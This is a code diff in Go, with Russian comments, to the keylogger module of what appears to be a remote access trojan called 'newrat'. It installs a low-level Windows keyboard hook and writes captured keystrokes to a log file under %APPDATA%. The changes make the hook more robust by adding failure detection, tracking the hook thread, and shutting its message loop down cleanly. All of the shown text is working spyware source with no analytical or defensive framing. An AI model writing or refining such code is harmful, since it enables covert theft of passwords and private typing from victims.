@@ -5,6 +5,7 @@ package agent
 // M4: кейлоггер (WH_KEYBOARD_LL) с логом в %APPDATA%\newrat\keys.log и стеммер.
 
 import (
+	"errors"
 	"io"
 	"os"
 	"path/filepath"
@@ -21,6 +22,7 @@ const (
 	wmKeyUp      = 0x101
 	wmSysKeyDown = 0x104
 	wmSysKeyUp   = 0x105
+	wmQuit       = 0x12
 
 	keysMaxBytes = 2 << 20 // хвост лога ~2 МиБ, старше отрезается
 )
@@ -43,6 +45,7 @@ type keylogger struct {
 	caps    bool
 	idle    time.Time
 	hook    uintptr
+	tid     uintptr
 	lastVK  uint32
 	lastRep time.Time
 }
@@ -70,6 +73,7 @@ func (k *keylogger) start() error {
 		}
 	}
 	k.running = true
+	ready := make(chan uintptr, 1)
 	go func() {
 		cb := syscall.NewCallback(func(code int, wparam uintptr, lparam uintptr) uintptr {
 			if code >= 0 {
@@ -81,8 +85,22 @@ func (k *keylogger) start() error {
 		})
 		// WH_KEYBOARD_LL не требует DLL, но поток с циклом сообщений обязателен
 		k.hook, _, _ = procSetWindowsHookExW.Call(whKeyboardLL, cb, 0, 0)
+		k.tid, _, _ = procGetCurrentThreadId.Call()
+		ready <- k.hook
 		msgLoop()
 	}()
+	select {
+	case h := <-ready:
+		if h == 0 {
+			k.running = false
+			if k.f != nil {
+				_ = k.f.Close()
+				k.f = nil
+			}
+			return errors.New("SetWindowsHookEx: не удалось поставить хук")
+		}
+	case <-time.After(3 * time.Second):
+	}
 	return nil
 }
 
@@ -110,6 +128,10 @@ func (k *keylogger) stop() {
 	if k.hook != 0 {
 		procUnhookWindowsHookEx.Call(k.hook)
 		k.hook = 0
+	}
+	if k.tid != 0 {
+		procPostThreadMessageW.Call(k.tid, wmQuit, 0, 0)
+		k.tid = 0
 	}
 	k.write("\n")
 	if k.f != nil {
